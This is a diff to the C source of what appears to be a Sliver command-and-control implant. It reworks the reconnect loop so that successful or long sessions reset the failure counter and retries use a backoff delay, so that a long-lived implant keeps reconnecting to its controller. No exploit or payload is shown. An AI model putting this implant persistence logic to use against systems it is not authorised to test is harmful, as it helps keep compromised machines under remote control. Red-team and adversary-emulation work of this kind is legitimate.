@@ -140,21 +140,38 @@ int sliver_implant_run(const char *argv0) {
   }
 
   {
-    int attempts = 0;
+    int consecutive = 0;
     int max_errors = sliver_config_max_connection_errors();
-    long long reconnect_ms = sliver_runtime_reconnect_interval_ns() / 1000000LL;
-    if (reconnect_ms <= 0) {
-      reconnect_ms = 60000;
+    long long base_ms = sliver_runtime_reconnect_interval_ns() / 1000000LL;
+    if (base_ms <= 0) {
+      base_ms = 60000;
     }
     for (;;) {
-      (void)sliver_session_run(&cfg);
-      attempts++;
-      if (max_errors > 0 && attempts > max_errors) {
-        LOG_ERROR("giving up after %d connection attempts", attempts);
+      uint64_t started = (uint64_t)sliver_now_ms();
+      int rc = sliver_session_run(&cfg);
+      uint64_t ran_ms = (uint64_t)sliver_now_ms() - started;
+      long long delay;
+
+      /* A session that actually worked (clean end, or it stayed up long enough to be
+       * useful) is not a failure: reset the counter so a long-lived implant never
+       * "gives up" just because it reconnected a thousand times over weeks. Only a run
+       * of short-lived failures counts towards the limit. */
+      if (rc == 0 || ran_ms >= 60000) {
+        if (consecutive != 0) {
+          LOG_INFO("session ran %llu ms, reconnect counter reset", (unsigned long long)ran_ms);
+        }
+        consecutive = 0;
+      } else {
+        consecutive++;
+      }
+      if (max_errors > 0 && consecutive > max_errors) {
+        LOG_ERROR("giving up after %d consecutive connection failures", consecutive);
         return 1;
       }
-      LOG_INFO("reconnect in %lld ms (attempt %d/%d)", reconnect_ms, attempts, max_errors);
-      sliver_sleep_ms((uint32_t)reconnect_ms);
+      delay = sliver_runtime_reconnect_delay_ms(base_ms, consecutive);
+      LOG_INFO("reconnect in %lld ms (consecutive failures %d/%d)", delay, consecutive,
+               max_errors);
+      sliver_sleep_ms((uint32_t)delay);
     }
   }
 #endif /* SLIVER_IS_BEACON */
